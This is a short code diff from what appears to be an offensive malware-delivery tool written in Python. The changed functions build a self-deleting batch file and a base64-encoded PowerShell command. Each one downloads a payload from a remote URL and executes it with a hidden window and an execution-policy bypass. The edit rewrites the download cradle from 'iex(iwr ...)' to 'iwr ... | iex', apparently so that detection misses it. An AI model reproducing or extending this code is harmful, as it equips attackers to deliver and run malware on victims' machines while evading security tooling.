@@ -669,7 +669,7 @@ def _generate_run_cmd(download_url):
     """Generate a batch file that downloads and runs the payload via PowerShell."""
     return (
         '@echo off\r\n'
-        f'powershell -w 1 -ep bypass -c "iex(iwr \'{download_url}\' -useb)"\r\n'
+        f'powershell -w 1 -ep bypass -c "iwr \'{download_url}\' -useb | iex"\r\n'
         'del %~f0\r\n'
     )
 
@@ -739,7 +739,7 @@ def _apply_cradle_evasion():
             cmd = _generate_stage0(url).rstrip('\n')
             _remove_stage0()
         else:
-            cmd = f'iex(iwr {url})'
+            cmd = f'iwr {url} -useb | iex'
         enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
         new_line = f'let PAYLOAD_COMMAND = `powershell -w 1 -e {enc}`;'
     elif state._delivery_method == 'lolbin':
